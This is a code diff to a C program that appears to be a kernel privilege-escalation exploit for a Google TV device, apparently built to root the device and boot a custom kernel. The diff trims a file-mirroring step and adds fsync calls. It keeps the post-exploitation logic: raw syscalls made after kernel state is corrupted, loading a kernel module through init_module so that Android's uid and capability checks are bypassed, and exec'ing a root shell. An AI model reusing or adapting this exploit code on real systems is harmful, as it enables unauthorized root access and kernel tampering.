@@ -100,10 +100,13 @@ int fake_sys(int sys, int arg1, int arg2, int arg3)
 
 }
 
-/* Write a string using only int 0x80 (safe after clobber) */
+/* Write a string using only int 0x80 (safe after clobber).
+ * fsync(1) after every write so redirected output reaches disk
+ * before the next syscall can hit corrupted kernel state. */
 static void safe_write(const char *s, int len)
 {
 	fake_sys(__NR_write, 1, (int)s, len);
+	fake_sys(__NR_fsync, 1, 0, 0);
 }
 
 int getprivs(unsigned long kstack, unsigned long vdso)
@@ -298,110 +301,17 @@ int main(int argc, char * argv[])
 			}
 		}
 
-		struct { long sec; long nsec; } ts = { 2, 0 };
-		fake_sys(__NR_nanosleep, (int)&ts, 0, 0);
-
 		/* -m /path/to.ko [params]: load module via init_module(2)
 		 * directly, bypassing Android's toolbox insmod which does
 		 * its own userspace capability/uid checks.
 		 *
-		 * ramboot.ko expects files at /tmp/ramboot/ but on stock
-		 * Google TV they're staged at the .ko's directory. Mirror
-		 * them in-process (we have uid=0 here, execve strips it). */
+		 * Minimal syscalls only: open .ko, read, init_module.
+		 * Every extra syscall risks hitting corrupted kernel state. */
 		if (argc > 2 && argv[1][0] == '-' && argv[1][1] == 'm') {
 			char *ko_path = argv[2];
 			char *ko_params = (argc > 3) ? argv[3] : "";
-
-			/* Derive staging dir from .ko path */
 			int ko_len = 0;
 			while (ko_path[ko_len]) ko_len++;
-			int last_slash = -1;
-			{ int k; for (k = ko_len - 1; k >= 0; k--) {
-				if (ko_path[k] == '/') { last_slash = k; break; }
-			}}
-			int dir_len = (last_slash >= 0) ? last_slash + 1 : 0;
-
-			/* mkdir /tmp/ramboot (0755) */
-			fake_sys(__NR_mkdir, (int)"/tmp/ramboot", 0755, 0);
-
-			/* Mirror staging files to /tmp/ramboot/ */
-			{
-				static char cpbuf[65536];
-				static const char *fnames[] = {
-					"vmlinuz", "initrd", "cmdline",
-					"subarch", "ce4100.dtb", "dryrun",
-					(const char *)0
-				};
-				int fi;
-				for (fi = 0; fnames[fi]; fi++) {
-					int nlen = 0;
-					while (fnames[fi][nlen]) nlen++;
-
-					/* Build source path: staging_dir + name */
-					char src[256];
-					int si = 0;
-					{ int k; for (k = 0; k < dir_len && si < 240; k++)
-						src[si++] = ko_path[k]; }
-					{ int k; for (k = 0; k < nlen && si < 255; k++)
-						src[si++] = fnames[fi][k]; }
-					src[si] = 0;
-
-					/* Build dest path: /tmp/ramboot/ + name */
-					char dst[256];
-					int di = 0;
-					{ const char *p = "/tmp/ramboot/";
-					  while (*p) dst[di++] = *p++; }
-					{ int k; for (k = 0; k < nlen; k++)
-						dst[di++] = fnames[fi][k]; }
-					dst[di] = 0;
-
-					int sfd = fake_sys(__NR_open, (int)src, 0, 0);
-					if (sfd < 0) {
-						safe_write("[*] skip ", 9);
-						safe_write(fnames[fi], nlen);
-						safe_write(" (not found)\n", 13);
-						continue;
-					}
-
-					/* O_WRONLY|O_CREAT|O_TRUNC = 0x241, mode 0644 */
-					int dfd = fake_sys(__NR_open, (int)dst, 0x241, 0644);
-					if (dfd < 0) {
-						safe_write("[-] create ", 11);
-						safe_write(dst, di);
-						safe_write(" failed\n", 8);
-						fake_sys(__NR_close, sfd, 0, 0);
-						continue;
-					}
-
-					int copied = 0, rn;
-					do {
-						rn = fake_sys(__NR_read, sfd,
-							      (int)cpbuf, 65536);
-						if (rn > 0) {
-							fake_sys(__NR_write, dfd,
-								 (int)cpbuf, rn);
-							copied += rn;
-						}
-					} while (rn > 0);
-					fake_sys(__NR_close, sfd, 0, 0);
-					fake_sys(__NR_close, dfd, 0, 0);
-
-					safe_write("[+] ", 4);
-					safe_write(fnames[fi], nlen);
-					safe_write(" -> /tmp/ramboot/ (", 19);
-					{
-						char nb[16]; int ni = 0, t = copied;
-						if (t == 0) { nb[ni++] = '0'; }
-						else {
-							char tmp[16]; int ti = 0;
-							while (t > 0) { tmp[ti++] = '0' + t % 10; t /= 10; }
-							while (ti > 0) nb[ni++] = tmp[--ti];
-						}
-						safe_write(nb, ni);
-					}
-					safe_write(")\n", 2);
-				}
-			}
 
 			char ko_buf[262144];
 
@@ -456,6 +366,12 @@ int main(int argc, char * argv[])
 				safe_write("\n", 1);
 			}
 			fake_sys(__NR_exit, mr != 0 ? 1 : 0, 0, 0);
+		}
+
+		/* Brief sleep before shell exec (not needed for -m) */
+		{
+			struct { long sec; long nsec; } ts = { 2, 0 };
+			fake_sys(__NR_nanosleep, (int)&ts, 0, 0);
 		}
 
 		/* exec shell via int 0x80.
